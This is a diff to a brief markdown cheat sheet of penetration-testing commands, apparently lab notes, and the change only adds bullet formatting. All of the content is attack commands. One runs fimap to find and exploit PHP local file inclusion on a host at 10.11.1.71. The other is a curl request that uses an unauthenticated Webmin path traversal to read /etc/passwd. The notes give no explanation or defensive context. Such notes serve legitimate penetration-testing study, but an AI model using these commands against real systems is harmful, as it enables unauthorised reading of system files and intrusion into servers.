@@ -1,8 +1,8 @@
 # Search vulnerabilities
 ## Search LFI for PHP
 https://github.com/kurobeats/fimap
-`./fimap.py -H -u 'http://10.11.1.71' -d 3 -w /tmp/urllist`
-`./fimap.py -m -l /tmp/urllist`
+* `./fimap.py -H -u 'http://10.11.1.71' -d 3 -w /tmp/urllist`
+* `./fimap.py -m -l /tmp/urllist`
 
 ## Search LFI for webmin
 `curl http://$ip:10000//unauthenticated/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/..%01/etc/passwd`
